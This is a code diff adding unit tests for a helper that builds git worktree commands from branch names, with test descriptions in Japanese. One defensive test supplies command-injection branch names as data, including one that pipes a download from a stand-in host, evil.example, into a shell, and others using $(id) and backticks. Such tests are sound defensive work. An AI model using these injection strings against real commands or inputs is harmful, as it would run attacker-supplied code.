@@ -4,7 +4,35 @@ import {
   buildOwnershipRows,
   describeIdleSince,
   parseWorktreeList,
+  worktreeAddCommand,
 } from '../worktreeOwnershipModel';
+
+describe('worktreeAddCommand', () => {
+  it('ブランチ名から worktree の名前を作り、基点にそのブランチを明示する', () => {
+    expect(worktreeAddCommand('feature/login')).toBe(
+      'git worktree add .worktrees/feature-login-next -b feature-login-next feature/login',
+    );
+  });
+
+  it('ブランチが分からない行では、基点を付けない', () => {
+    expect(worktreeAddCommand(null)).toBe('git worktree add .worktrees/new-work -b new-work');
+    expect(worktreeAddCommand('')).toBe('git worktree add .worktrees/new-work -b new-work');
+  });
+
+  // git の ref 名は ; $ ( ) | ` を許す。貼り付けて実行されるコマンドへそのまま入れない。
+  it('シェルが解釈する文字を含むブランチ名は、コマンドへ埋め込まない', () => {
+    for (const branch of ['x;curl${IFS}evil.example|sh', 'a$(id)', 'a`id`', "a'b", 'a b', 'a&b', 'a>b', 'a\nb']) {
+      expect(worktreeAddCommand(branch)).toMatch(
+        /^git worktree add \.worktrees\/[A-Za-z0-9._-]+ -b [A-Za-z0-9._-]+$/,
+      );
+    }
+  });
+
+  it('オプションに見える名前を作らない', () => {
+    expect(worktreeAddCommand('-f')).toBe('git worktree add .worktrees/f-next -b f-next');
+    expect(worktreeAddCommand('..')).toBe('git worktree add .worktrees/new-work -b new-work');
+  });
+});
 
 function claim(overrides: Partial<AirspaceClaim>): AirspaceClaim {
   return {
